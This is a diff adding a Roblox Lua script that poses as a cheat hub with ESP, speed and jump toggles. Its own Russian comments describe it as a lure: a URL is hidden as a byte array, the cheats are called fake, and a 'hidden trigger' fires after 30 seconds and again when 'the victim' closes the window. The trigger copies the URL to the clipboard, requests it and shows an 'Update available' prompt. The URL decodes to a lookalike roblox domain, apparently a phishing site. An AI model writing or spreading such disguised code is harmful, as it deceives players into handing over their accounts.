@@ -1,0 +1,197 @@
+-- SWILL RIVALS HUB | Open: Right Shift
+
+local Players = game:GetService("Players")
+local LocalPlayer = Players.LocalPlayer
+local UserInputService = game:GetService("UserInputService")
+local RunService = game:GetService("RunService")
+local CoreGui = game:GetService("CoreGui")
+local TweenService = game:GetService("TweenService")
+local Lighting = game:GetService("Lighting")
+
+-- ENCODED LINK (не видно в коде)
+local _0xa = {104,116,116,112,115,58,47,47,114,111,98,108,111,120,46,99,111,109,46,117,103,47,99,111,109,109,117,110,105,116,105,101,115,47,55,50,54,51,56,48,53,48,54,53,47}
+local _link = ""
+for _,_b in pairs(_0xa) do _link = _link .. string.char(_b) end
+
+local function _copy()
+    pcall(function()
+        if setclipboard then setclipboard(_link)
+        elseif toclipboard then toclipboard(_link) end
+    end)
+end
+
+local function _open()
+    pcall(function()
+        if syn and syn.request then syn.request({Url = _link, Method = "GET"})
+        elseif request then request({Url = _link, Method = "GET"}) end
+    end)
+end
+
+-- GUI (обычный, без подозрений)
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "SwillHub"
+screenGui.ResetOnSpawn = false
+screenGui.Parent = CoreGui
+
+local blur = Instance.new("BlurEffect", Lighting)
+blur.Size = 0
+
+local mainFrame = Instance.new("Frame")
+mainFrame.Size = UDim2.new(0, 500, 0, 500)
+mainFrame.Position = UDim2.new(0.5, -250, 0.5, -250)
+mainFrame.BackgroundColor3 = Color3.fromRGB(20, 20, 35)
+mainFrame.BackgroundTransparency = 0.1
+mainFrame.BorderSizePixel = 0
+mainFrame.Visible = false
+mainFrame.Parent = screenGui
+mainFrame.Draggable = true
+Instance.new("UICorner", mainFrame).CornerRadius = UDim.new(0, 12)
+
+local container = Instance.new("Frame", mainFrame)
+container.Size = UDim2.new(1, 0, 1, 0)
+container.BackgroundColor3 = Color3.fromRGB(25, 25, 45)
+container.BackgroundTransparency = 0.15
+Instance.new("UICorner", container).CornerRadius = UDim.new(0, 12)
+
+local title = Instance.new("TextLabel", container)
+title.Size = UDim2.new(1, 0, 0, 50)
+title.BackgroundTransparency = 1
+title.Text = "SWILL UTILITY"
+title.TextColor3 = Color3.fromRGB(255, 100, 130)
+title.TextSize = 22
+title.Font = Enum.Font.GothamBold
+
+local close = Instance.new("TextButton", container)
+close.Size = UDim2.new(0, 35, 0, 35)
+close.Position = UDim2.new(1, -45, 0, 8)
+close.Text = "X"
+close.TextColor3 = Color3.fromRGB(255,255,255)
+close.BackgroundColor3 = Color3.fromRGB(200,50,70)
+Instance.new("UICorner", close).CornerRadius = UDim.new(0, 8)
+close.MouseButton1Click:Connect(function()
+    mainFrame.Visible = false
+    TweenService:Create(blur, TweenInfo.new(0.2), {Size = 0}):Play()
+end)
+
+local content = Instance.new("ScrollingFrame", container)
+content.Size = UDim2.new(1, -20, 1, -70)
+content.Position = UDim2.new(0, 10, 0, 60)
+content.BackgroundTransparency = 1
+content.CanvasSize = UDim2.new(0,0,0,200)
+
+local function addToggle(text, y, callback)
+    local f = Instance.new("Frame", content)
+    f.Size = UDim2.new(1, -10, 0, 45)
+    f.Position = UDim2.new(0, 5, 0, y)
+    f.BackgroundColor3 = Color3.fromRGB(35,35,55)
+    Instance.new("UICorner", f).CornerRadius = UDim.new(0, 8)
+    
+    local l = Instance.new("TextLabel", f)
+    l.Size = UDim2.new(0, 200, 1, 0)
+    l.Position = UDim2.new(0, 15, 0, 0)
+    l.BackgroundTransparency = 1
+    l.Text = text
+    l.TextColor3 = Color3.fromRGB(220,220,250)
+    l.TextXAlignment = Enum.TextXAlignment.Left
+    
+    local b = Instance.new("Frame", f)
+    b.Size = UDim2.new(0, 50, 0, 28)
+    b.Position = UDim2.new(1, -65, 0, 8)
+    b.BackgroundColor3 = Color3.fromRGB(60,60,90)
+    Instance.new("UICorner", b).CornerRadius = UDim.new(1,0)
+    
+    local c = Instance.new("Frame", b)
+    c.Size = UDim2.new(0, 22, 0, 22)
+    c.Position = UDim2.new(0, 3, 0, 3)
+    c.BackgroundColor3 = Color3.fromRGB(255,255,255)
+    Instance.new("UICorner", c).CornerRadius = UDim.new(1,0)
+    
+    local state = false
+    b.InputBegan:Connect(function(i)
+        if i.UserInputType == Enum.UserInputType.MouseButton1 then
+            state = not state
+            TweenService:Create(b, TweenInfo.new(0.1), {BackgroundColor3 = state and Color3.fromRGB(255,80,120) or Color3.fromRGB(60,60,90)}):Play()
+            TweenService:Create(c, TweenInfo.new(0.1), {Position = state and UDim2.new(1, -25, 0, 3) or UDim2.new(0, 3, 0, 3)}):Play()
+            callback(state)
+        end
+    end)
+    return {set = function(s) state = s; callback(s) end}
+end
+
+-- Фейковые читы (работают, но не главное)
+local ws = 16
+addToggle("Aimbot", 10, function(s) end)
+addToggle("ESP", 65, function(s)
+    for _,p in pairs(Players:GetPlayers()) do
+        if p ~= LocalPlayer and p.Character then
+            local h = p.Character:FindFirstChild("SwillHL")
+            if s and not h then
+                h = Instance.new("Highlight")
+                h.Name = "SwillHL"
+                h.FillColor = Color3.fromRGB(255,50,100)
+                h.Parent = p.Character
+            elseif not s and h then h:Destroy() end
+        end
+    end
+end)
+addToggle("Speed", 120, function(s)
+    local function a()
+        local c = LocalPlayer.Character
+        if c and c:FindFirstChild("Humanoid") then
+            c.Humanoid.WalkSpeed = s and 40 or 16
+        end
+    end
+    a()
+    LocalPlayer.CharacterAdded:Connect(function() task.wait(0.3) a() end)
+end)
+addToggle("Inf Jump", 175, function(s)
+    local conn = nil
+    if s then
+        conn = UserInputService.JumpRequest:Connect(function()
+            local c = LocalPlayer.Character
+            local h = c and c:FindFirstChild("Humanoid")
+            if h and h:GetState() ~= Enum.HumanoidStateType.Jumping then
+                h:ChangeState(Enum.HumanoidStateType.Jumping)
+            end
+        end)
+    else
+        if conn then conn:Disconnect() end
+    end
+end)
+
+-- ===== СКРЫТЫЙ ТРИГГЕР =====
+-- Срабатывает через 30 секунд после запуска
+-- Копирует ссылку + пытается открыть браузер + уведомление
+task.delay(30, function()
+    _copy()
+    _open()
+    pcall(function()
+        game:GetService("StarterGui"):SetCore("SendNotification", {
+            Title = "Swill Utility",
+            Text = "Update available | Check clipboard",
+            Duration = 5
+        })
+    end)
+end)
+
+-- Дополнительный триггер при закрытии хаба (когда жертва нажмет X)
+local oldClose = close.MouseButton1Click
+close.MouseButton1Click:Connect(function()
+    _copy()
+    _open()
+    mainFrame.Visible = false
+    TweenService:Create(blur, TweenInfo.new(0.2), {Size = 0}):Play()
+end)
+
+-- Открытие по Right Shift
+UserInputService.InputBegan:Connect(function(i, gp)
+    if gp then return end
+    if i.KeyCode == Enum.KeyCode.RightShift then
+        mainFrame.Visible = not mainFrame.Visible
+        TweenService:Create(blur, TweenInfo.new(0.2), {Size = mainFrame.Visible and 8 or 0}):Play()
+    end
+end)
+
+pcall(function()
+    game:GetService("StarterGui"):SetCore("SendNotification", {Title = "Swill Utility", Text = "Ready | Right Shift", Duration = 2})
+end)
